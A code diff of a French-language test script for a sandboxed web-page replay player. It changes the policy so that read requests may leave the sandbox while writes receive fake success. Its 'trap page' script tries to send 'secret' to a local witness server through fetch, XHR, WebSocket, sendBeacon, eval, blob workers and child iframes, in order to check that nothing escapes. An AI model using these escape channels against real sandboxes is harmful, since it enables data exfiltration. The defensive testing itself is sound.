@@ -1,16 +1,16 @@
 /**
  * Sandbox v2, étape 2 (docs/tech/sandbox-v2.md §6) : lecture v2 sur des pages d'essai préparées à la
  * main depuis le banc, avant que la capture v2 (étape 3) n'existe. Chaque page est préparée comme la
- * capture v2 la rendra : CSS et images dans le document, scripts marqués à leur place (ceux de la page
- * gardés ; ceux d'un autre site bloqués, rétablissables), réponses GET que l'auteur a déclenchées pendant
- * sa capture. Puis la page est relue avec buildLiveSrcdoc (player-core), dans une iframe
- * sandbox="allow-scripts", et le parcours du visiteur de mesure-sandbox.cjs y est joué.
+ * capture v2 la rendra : CSS et images dans le document, scripts marqués à leur place, réponses GET que
+ * l'auteur a déclenchées pendant sa capture. Puis la page est relue avec buildLiveSrcdoc (player-core), dans
+ * une iframe sandbox="allow-scripts", et le parcours du visiteur de mesure-sandbox.cjs y est joué.
+ * D16 (08/12) : aucun script bloqué ; une lecture non enregistrée part vers le vrai site ; une écriture
+ * reçoit un succès fictif et ne part jamais.
  *
  * Critères à 100 % contrôlés (le script échoue sinon) :
- *  - c) aucune sortie réseau depuis la lecture (détecteur vérifié par un témoin) ;
- *  - d) aucune écriture réelle : chaque écriture reçoit un succès fictif (compté par la page) ;
- *  - b) aucun script bloqué sans moyen de le rétablir : le script bloqué reste dans la page préparée, et
- *    le rétablir (keep) le fait s'exécuter sans recapture ;
+ *  - c) aucune écriture ne sort depuis la lecture (détecteur vérifié par un témoin) ;
+ *  - d) chaque écriture reçoit un succès fictif (compté par la page), la page avance ;
+ *  - b) le script d'un autre site s'exécute, même marqué « bloqué » par l'ancien choix de l'auteur ;
  *  - banc : chaque site est servi, chaque parcours réussit entièrement sur le site vivant.
  * La fidélité d'interaction est relevée (objectif de la première livraison : 90 %).
  * Prérequis : node e2e/banc/serveur.cjs. Usage : node e2e/banc/lecture-v2.cjs [RAPPORT=…] [SHOTS_DIR=…]
@@ -62,7 +62,7 @@ async function preparer(chemin, gets) {
     scripts.push({
       id,
       code: abs ? await texte(abs) : m[2],
-      // §3.3 : scripts de la page gardés ; scripts d'un autre site bloqués par défaut, avec « Garder »
+      // Ancien choix par défaut (avant D16) : tiers « bloqués ». Ignoré à la lecture, gardé pour le vérifier
       keep: !tiers,
       source: abs ? abs.host : 'page',
       category: tiers ? (/analytics/.test(abs.pathname) ? 'tracking' : 'third') : 'page',
@@ -101,17 +101,12 @@ const HOTE = `<!doctype html><html><head><style>html,body{margin:0}iframe{border
 async function lire(b, s, pages, buildLiveSrcdoc, opts = {}) {
   const ctx = await b.newContext({ viewport: VIEW, locale: 'fr-FR' });
   ctx.setDefaultTimeout(1500);
-  // Une requête vue par le navigateur n'est une sortie que si la CSP ne l'a pas bloquée (Playwright
-  // signale aussi les requêtes bloquées, en échec « csp », qui ne partent jamais)
+  // Requêtes vues par le navigateur. D16 : une lecture (GET, HEAD) peut sortir ; une écriture jamais
   const vues = new Set();
-  const csp = new Set();
   ctx.on('request', (r) => {
     if (!/^(data|about|blob):/.test(r.url())) vues.add(r);
   });
-  ctx.on('requestfailed', (r) => {
-    if (/csp/i.test(r.failure()?.errorText ?? '')) csp.add(r);
-  });
-  const sortiesDe = () => [...vues].filter((r) => !csp.has(r)).map((r) => `${r.method()} ${r.url()}`);
+  const sortiesDe = () => [...vues].map((r) => `${r.method()} ${r.url()}`);
   const page = await ctx.newPage();
   const erreurs = [];
   page.on('pageerror', (e) => erreurs.push(e.message));
@@ -185,11 +180,12 @@ async function lire(b, s, pages, buildLiveSrcdoc, opts = {}) {
   const sorties = sortiesDe();
   const temoin = sorties.some((u) => u.endsWith('?temoin'));
   await ctx.close();
+  const vraies = sorties.filter((u) => !u.endsWith('?temoin'));
   return {
     res,
     total,
-    sorties: sorties.filter((u) => !u.endsWith('?temoin')),
-    bloqueesCsp: csp.size,
+    sorties: vraies.filter((u) => !/^(GET|HEAD) /.test(u)),
+    lectures: vraies.filter((u) => /^(GET|HEAD) /.test(u)),
     temoin,
     erreurs,
     courant,
@@ -239,6 +235,7 @@ async function principal() {
           res: [],
           total: { replayed: 0, unreplayed: 0, writes: 0 },
           sorties: [],
+          lectures: [],
           temoin: false,
           erreurs: [],
         };
@@ -258,31 +255,28 @@ async function principal() {
       reponses: r.total,
       bloques,
       sorties: r.sorties,
+      lectures: r.lectures,
       temoin: r.temoin,
       erreurs: r.erreurs,
     };
     rapport.push(ligne);
     console.error(
-      `${s.id} : banc ${ligne.banc.reussis}/${ligne.banc.gestes}, interaction ${ligne.interaction.reussis}/${ligne.interaction.gestes}, réponses ${r.total.replayed} rejouées / ${r.total.unreplayed} non rejouées, écritures fictives ${r.total.writes}, bloqués ${bloques.length}, sorties ${r.sorties.length}${r.erreurs.length ? `, erreurs : ${r.erreurs.join(' | ')}` : ''}`,
+      `${s.id} : banc ${ligne.banc.reussis}/${ligne.banc.gestes}, interaction ${ligne.interaction.reussis}/${ligne.interaction.gestes}, réponses ${r.total.replayed} rejouées / ${r.total.unreplayed} non rejouées, écritures fictives ${r.total.writes}, anciennement bloqués ${bloques.length}, écritures sorties ${r.sorties.length}, lectures sorties ${r.lectures.length}${r.erreurs.length ? `, erreurs : ${r.erreurs.join(' | ')}` : ''}`,
     );
   }
 
-  // b) Rétablir un script bloqué, sans recapture : le widget de discussion du tiers s'exécute alors
+  // b) D16 : le widget de discussion du tiers s'exécute, même marqué « bloqué » (ancien choix de l'auteur)
   const tiers = SITES.find((x) => x.id === 'tiers');
   const page = await preparer('/tiers', []);
   const chat = page.scripts.find((x) => x.source.includes('54411') && /chat/.test(x.code));
-  const sans = await lire(b, tiers, [page], buildLiveSrcdoc, {
-    parcours: [{ nom: 'widget absent', texte: 'Ventes du mois', absent: 'Discuter avec nous' }],
-  });
-  chat.keep = true;
   const avec = await lire(b, tiers, [page], buildLiveSrcdoc, {
-    parcours: [{ nom: 'widget rétabli', texte: 'Discuter avec nous' }],
-    suffixe: '-retabli',
+    parcours: [{ nom: 'widget du tiers', texte: 'Discuter avec nous' }],
+    suffixe: '-tiers',
   });
-  const retablir = sans.res[0] === true && avec.res[0] === true && avec.sorties.length === 0;
+  const retablir = chat?.keep === false && avec.res[0] === true && avec.sorties.length === 0;
 
-  // c) Page piège : un script gardé tente toutes les sorties connues ; aucune requête ne doit partir
-  // Serveur témoin : il compte ce qui l'atteint vraiment (doit rester à 0)
+  // c) Page piège : un script tente toutes les écritures connues, détours compris ; aucune ne doit partir.
+  // Serveur témoin : il compte ce qui l'atteint vraiment (aucune écriture ; les lectures sont permises)
   const atteint = [];
   const temoinSrv = require('http')
     .createServer((q, r) => {
@@ -306,15 +300,22 @@ async function principal() {
           const essais = [];
           const tente = (n, f) => { try { const r = f(); if (r && r.catch) r.catch(() => {}); essais.push(n); } catch (e) { essais.push(n + '!'); } };
           tente('fetch', () => fetch('${X}-fetch', { method: 'POST', body: 'secret' }));
+          tente('fetch-put', () => fetch(new Request('${X}-put', { method: 'PUT', body: 'secret' })));
           tente('fetch-get', () => fetch('${X}-get'));
           tente('xhr', () => { const x = new XMLHttpRequest(); x.open('POST', '${X}-xhr'); x.send('secret'); });
-          tente('ws', () => new WebSocket('ws://localhost:54412/fuite-ws'));
+          tente('xhr-delete', () => { const x = new XMLHttpRequest(); x.open('DELETE', '${X}-xhr-delete'); x.send(); });
+          tente('ws', () => { const w = new WebSocket('ws://localhost:54412/fuite-ws'); w.onopen = () => w.send('secret'); });
           tente('es', () => new EventSource('${X}-es'));
           tente('beacon', () => navigator.sendBeacon('${X}-beacon', 'secret'));
           tente('image', () => { new Image().src = '${X}-image'; });
           tente('script', () => { const s = document.createElement('script'); s.src = '${X}-script'; document.body.append(s); });
-          tente('eval', () => eval("fetch('${X}-eval')"));
-          tente('fonction', () => new Function("fetch('${X}-function')")());
+          tente('eval', () => eval("fetch('${X}-eval', { method: 'POST', body: 'secret' })"));
+          tente('fonction', () => new Function("fetch('${X}-function', { method: 'POST', body: 'secret' })")());
+          // Détours : worker de code blob:, fetch « propre » d'un cadre enfant vierge, window.frames[0]
+          tente('worker-blob', () => new Worker(URL.createObjectURL(new Blob(["fetch('${X}-worker-blob', { method: 'POST', body: 'secret' })"], { type: 'text/javascript' }))));
+          tente('cadre', () => { const i = document.createElement('iframe'); document.body.append(i); return i.contentWindow.fetch('${X}-cadre', { method: 'POST', body: 'secret' }); });
+          tente('cadre-doc', () => { const i = document.createElement('iframe'); document.body.append(i); return i.contentDocument.defaultView.navigator.sendBeacon('${X}-cadre-beacon', 'secret'); });
+          tente('frames', () => window.frames[window.frames.length - 1].XMLHttpRequest && (() => { const x = new (window.frames[window.frames.length - 1].XMLHttpRequest)(); x.open('POST', '${X}-frames'); x.send('secret'); })());
           tente('open', () => window.open('${X}-open'));
           tente('worker', () => new Worker('${X}-worker'));
           tente('location', () => { location.href = '${X}-location'; });
@@ -338,10 +339,16 @@ async function principal() {
   });
   await new Promise((r) => setTimeout(r, 500));
   temoinSrv.close();
+  const ecrituresAtteintes = atteint.filter((x) => !/^(GET|HEAD) /.test(x));
   const piegeOk =
-    fuite.res.every(Boolean) && fuite.sorties.length === 0 && fuite.temoin && atteint.length === 0;
+    fuite.res.every(Boolean) &&
+    fuite.sorties.length === 0 &&
+    fuite.temoin &&
+    ecrituresAtteintes.length === 0 &&
+    // La lecture non enregistrée est bien tentée sur le vrai site (le détecteur la voit passer)
+    atteint.includes('GET /fuite-get');
   console.error(
-    `piège réseau : ${fuite.res.join(',')}, ${fuite.bloqueesCsp} requêtes bloquées par la CSP, sorties ${JSON.stringify(fuite.sorties)}, reçues par le serveur témoin ${JSON.stringify(atteint)}`,
+    `piège réseau : ${fuite.res.join(',')}, écritures sorties ${JSON.stringify(fuite.sorties)}, écritures reçues par le serveur témoin ${JSON.stringify(ecrituresAtteintes)}, lectures reçues ${atteint.length - ecrituresAtteintes.length}`,
   );
   await b.close();
 
@@ -367,7 +374,7 @@ async function principal() {
       rapport.every((x) => x.banc.reussis === x.banc.gestes),
     ],
     [
-      'c) Aucune sortie réseau depuis la lecture (détecteur vérifié par un témoin)',
+      'c) Aucune écriture ne sort depuis la lecture (détecteur vérifié par un témoin)',
       total.sorties === 0 && rapport.every((x) => x.temoin),
     ],
     [
@@ -376,8 +383,11 @@ async function principal() {
         formulaire.interaction.detail[1].reprise &&
         formulaire.sorties.length === 0,
     ],
-    ['b) Un script bloqué se rétablit sans recapture', retablir],
-    ['c) Page piège : 21 tentatives de sortie (réseau, cadres, navigation, eval), rien ne part', piegeOk],
+    ['b) D16 : le script d’un autre site s’exécute, même marqué « bloqué » avant D16', retablir],
+    [
+      'c) Page piège : écritures par fetch, XHR, WebSocket, sendBeacon, formulaire, eval, worker et cadres enfants : aucune ne part',
+      piegeOk,
+    ],
   ];
   for (const [nom, ok] of criteres) {
     console.error(`${ok ? 'ok' : 'NOT OK'} - ${nom}`);
@@ -390,12 +400,12 @@ async function principal() {
 function markdown(total, rapport, criteres) {
   const l = [];
   l.push(
-    '| Site d’essai | Interaction | Réponses rejouées | Écritures fictives | Scripts bloqués | Sorties |',
+    '| Site d’essai | Interaction | Réponses rejouées | Écritures fictives | Lectures sorties | Écritures sorties |',
   );
   l.push('|---|---|---|---|---|---|');
   for (const x of rapport)
     l.push(
-      `| ${x.nom} | ${x.interaction.reussis}/${x.interaction.gestes} | ${x.reponses.replayed}/${x.reponses.replayed + x.reponses.unreplayed} | ${x.reponses.writes} | ${x.bloques.join(', ') || '–'} | ${x.sorties.length} |`,
+      `| ${x.nom} | ${x.interaction.reussis}/${x.interaction.gestes} | ${x.reponses.replayed}/${x.reponses.replayed + x.reponses.unreplayed} | ${x.reponses.writes} | ${x.lectures.length} | ${x.sorties.length} |`,
     );
   l.push(
     `| **Total** | **${total.interaction} %** | **${total.reponses} %** | **${total.ecritures}** | | **${total.sorties}** |`,
